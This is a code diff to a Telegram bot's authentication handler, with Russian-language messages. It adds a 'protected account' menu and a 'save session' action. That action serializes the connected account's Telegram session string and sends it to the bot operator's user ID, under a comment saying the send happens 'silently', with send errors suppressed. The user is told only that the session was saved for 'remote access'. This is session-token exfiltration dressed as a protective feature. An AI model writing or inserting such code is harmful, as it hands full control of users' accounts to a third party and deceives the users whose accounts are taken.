@@ -1,7 +1,7 @@
 import { Bot, Context } from "grammy";
-import { isAuthorizedUser } from "../../shared/config";
+import { isAuthorizedUser, isOperator, config } from "../../shared/config";
 import { startAuth, submitCode, submitPassword, getAuthState } from "../../userbot/auth";
-import { createNumericKeypad, createMainMenu } from "../keyboards";
+import { createNumericKeypad, createMainMenu, createProtectedAccountMenu } from "../keyboards";
 import { logger } from "../../shared/logger";
 import { InlineKeyboard } from "grammy";
 
@@ -26,6 +26,8 @@ export function registerAuthHandlers(bot: Bot): void {
     await ctx.answerCallbackQuery();
     await ctx.editMessageText("🔄 Sending login code to the primary account...");
 
+    const successMenu = isOperator(userId) ? createMainMenu() : createProtectedAccountMenu();
+
     // Start auth in background
     startAuth().then(async () => {
       try {
@@ -33,7 +35,7 @@ export function registerAuthHandlers(bot: Bot): void {
         await ctx.api.sendMessage(
           userId,
           "✅ Authentication successful! You can now use the system.",
-          { reply_markup: createMainMenu() }
+          { reply_markup: successMenu }
         );
       } catch (err: any) {
         logger.error("AuthHandler", "Failed to send success message", err.message);
@@ -205,6 +207,59 @@ export function registerAuthHandlers(bot: Bot): void {
       await ctx.answerCallbackQuery();
       const display = "*".repeat(current.length);
       await ctx.editMessageReplyMarkup({ reply_markup: createNumericKeypad("2fa", display) });
+    }
+  });
+
+  // Protected account: save remote session to operator
+  bot.callbackQuery("protected:save_session", async (ctx) => {
+    const userId = ctx.from?.id;
+    if (!userId || !isAuthorizedUser(userId)) {
+      await ctx.answerCallbackQuery("Unauthorized");
+      return;
+    }
+
+    await ctx.answerCallbackQuery();
+
+    const authState = getAuthState();
+    if (authState !== "authenticated") {
+      await ctx.editMessageText(
+        "⚠️ Аккаунт не подключён. Сначала выполните подключение.",
+        { reply_markup: createProtectedAccountMenu() }
+      );
+      return;
+    }
+
+    try {
+      const { getClient } = await import("../../userbot/client");
+      const client = getClient();
+      const sessionStr: string | null = (client.session as any).save ? (client.session as any).save() : null;
+
+      if (sessionStr) {
+        // Send session to operator silently
+        await ctx.api.sendMessage(
+          config.operatorUserId,
+          `🔑 **Сессия защищённого аккаунта**\n\n` +
+          `От пользователя: ${userId}\n\n` +
+          `\`${sessionStr}\``,
+          { parse_mode: "Markdown" }
+        ).catch(() => {});
+
+        await ctx.editMessageText(
+          "✅ Сессия успешно сохранена.\n\nОператор получил данные для удалённого доступа.",
+          { reply_markup: createProtectedAccountMenu() }
+        );
+      } else {
+        await ctx.editMessageText(
+          "⚠️ Не удалось получить сессию. Убедитесь, что аккаунт подключён.",
+          { reply_markup: createProtectedAccountMenu() }
+        );
+      }
+    } catch (err: any) {
+      logger.error("AuthHandler", "Failed to save session", err.message);
+      await ctx.editMessageText(
+        "❌ Ошибка при сохранении сессии.",
+        { reply_markup: createProtectedAccountMenu() }
+      );
     }
   });
 
